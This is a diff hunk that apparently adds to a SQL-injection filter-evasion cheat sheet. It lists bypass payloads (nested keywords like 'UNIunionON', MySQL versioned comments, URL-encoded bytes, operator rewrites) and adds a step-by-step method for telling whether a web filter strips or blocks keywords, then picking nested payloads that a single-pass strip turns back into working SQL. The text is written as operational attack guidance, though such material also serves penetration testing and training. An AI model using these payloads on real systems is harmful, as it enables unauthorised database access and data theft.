@@ -174,6 +174,14 @@ UNIunionON   SELECTselectT              # nested: a single-pass strip rebuilds t
 /*!50000UNION*/  /*!SELECT*/            # MySQL versioned comment executes the content
 UN%49ON                                 # url-encode one byte (%49='I')
 ```
+**Detect strip-vs-block FIRST — it decides the whole approach.** Send the bare blocked keyword alone and a
+`keyword+sentinel` twin (`union` vs `unionZZ`, `SELECT 1` vs `SELZZECT 1`) and diff: if the keyword simply
+*vanishes* from behaviour — a lone `union`/`select` returns the normal/unfiltered result, or a stripped
+operator leaves adjacent string literals so the query 500s while its comment-terminated twin returns clean —
+the filter STRIPS, not blocks. Go straight to the nested/doubled family above (`UNIunionON`, `SELECTselectT`,
+`FRFROMOM`), which a strip-once filter reconstitutes. A `' OR '1'='1` → 500 is a classic strip *tell* (the
+removed `OR` fuses `'' '1'='1'`), not a dead vector — don't discard it. Confirm the strip is single-pass
+before committing: test double→triple nesting; a *recursive* strip needs case-mix + comment splitting instead.
 ### Numeric / operator rewrites (dodge `=`, `1=1`, digits)
 ```
 1 LIKE 1    1 BETWEEN 1 AND 1    1 IN (1)    1 REGEXP 1      # equality without `=`
